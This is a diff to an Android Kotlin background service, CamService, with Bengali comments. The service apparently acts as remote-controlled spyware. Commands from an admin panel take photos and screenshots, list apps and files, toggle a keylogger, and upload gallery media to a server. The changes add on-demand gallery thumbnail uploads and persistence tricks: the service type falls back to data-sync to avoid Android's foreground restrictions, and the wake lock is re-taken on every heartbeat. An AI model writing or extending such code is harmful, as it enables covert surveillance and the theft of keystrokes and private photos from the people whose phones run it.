@@ -226,25 +226,41 @@ class CamService : Service() {
             .build()
     }
 
+    /**
+     * Android 12+ এ ব্যাকগ্রাউন্ড থেকে ফোরগ্রাউন্ড সার্ভিস শুরু করা সীমিত, আর
+     * Android 14-এ ক্যামেরা/মাইক টাইপ তখন নাও মিলতে পারে। তাই এক টাইপে না হলে
+     * পরের টা দিয়ে চেষ্টা করা হয় — অ্যাপ ক্র্যাশ করে না, শুধু লগে কারণ লেখা থাকে।
+     */
     private fun startForegroundSafe(text: String): Boolean {
-        return try {
-            val notif = buildNotification(text)
-            if (Build.VERSION.SDK_INT >= 30) {
-                ServiceCompat.startForeground(
-                    this,
-                    NOTIF_ID,
-                    notif,
-                    ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA or
-                        ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE,
-                )
-            } else {
+        val notif = buildNotification(text)
+        if (Build.VERSION.SDK_INT < 30) {
+            return try {
                 startForeground(NOTIF_ID, notif)
+                true
+            } catch (e: Exception) {
+                AppLog.add("notif error: ${e.message}")
+                false
             }
-            true
-        } catch (e: Exception) {
-            AppLog.add("notif error: ${e.message}")
-            false
         }
+        val types = intArrayOf(
+            ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA or
+                ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE,
+            ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA,
+            ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC,
+        )
+        var last: Exception? = null
+        for (type in types) {
+            try {
+                ServiceCompat.startForeground(this, NOTIF_ID, notif, type)
+                return true
+            } catch (e: Exception) {
+                last = e
+            }
+        }
+        AppLog.add(
+            "ফোরগ্রাউন্ড সার্ভিস চালু হয়নি: ${last?.message} — Android 12+ এ ফোনে অ্যাপটা একবার খুলে চালু করতে হয়",
+        )
+        return false
     }
 
     private fun updateNotif(text: String) {
@@ -294,6 +310,8 @@ class CamService : Service() {
                 try {
                     if (System.currentTimeMillis() - lastBeat > 20_000L) {
                         lastBeat = System.currentTimeMillis()
+                        // ১০ মিনিট পর wake lock নিজেই ছাড়া হয়ে যায় — আবার নিয়ে নিই
+                        acquireWakeLock()
                         val ok = withContext(Dispatchers.IO) { api.heartbeat() }
                         if (!ok) AppLog.add("হার্টবিট ব্যর্থ — সার্ভার/ইন্টারনেট দেখুন")
                         // নোটিফিকেশন কিউতে জমে থাকা আইটেম পাঠিয়ে দিই
@@ -349,6 +367,7 @@ class CamService : Service() {
             "apps" -> "অ্যাপ লিস্ট"
             "files" -> "ফাইল"
             "keys" -> "কী লগ"
+            "gallery" -> "গ্যালারি সিঙ্ক"
             else -> cmd.type
         }
         val secs = if (cmd.type == "photo" || cmd.type == "screenshot") 0 else cmd.duration.coerceIn(2, 600)
@@ -358,6 +377,16 @@ class CamService : Service() {
 
         try {
             val pair: Pair<Boolean, String?> = when (cmd.type) {
+                // প্যানেল থেকে চাপলে এখনই ফোনের নতুন ছবি/ভিডিওর থাম্বনেইল পাঠানো হয়
+                "gallery" -> {
+                    val res = withContext(Dispatchers.IO) {
+                        GallerySync.run(this@CamService, api, prefs)
+                    }
+                    AppLog.add("গ্যালারি সিঙ্ক: ${res.uploaded} টি পাঠানো হলো")
+                    withContext(Dispatchers.IO) { api.finishCommand(cmd.id, true, null) }
+                    true to null
+                }
+
                 // অ্যাডমিন প্যানেল থেকে চাওয়া হলে গ্যালারির আসল ফাইলটা পাঠানো হয়
                 "send_media" -> {
                     val payload = cmd.payload?.let { org.json.JSONObject(it) }
@@ -584,7 +613,7 @@ class CamService : Service() {
                 "keys" -> {
                     val payloadObj = cmd.payload?.let { org.json.JSONObject(it) }
                     val enabled = payloadObj?.optBoolean("enabled", true) ?: true
-                    ScreenService.setKeyLogEnabled(enabled)
+                    ScreenService.setKeyLogEnabled(prefs, enabled)
                     if (enabled) {
                         ServiceState.status = "কী লগ চালু — লিখদেখুন"
                         AppLog.add("কী লগ চালু হইছে 🔑")
@@ -594,6 +623,7 @@ class CamService : Service() {
                         AppLog.add("কী লগ বন্ধ হইছে 🔒")
                         updateNotif("কী লগ বন্ধ")
                     }
+                    withContext(Dispatchers.IO) { api.finishCommand(cmd.id, true, null) }
                     true to null
                 }
 
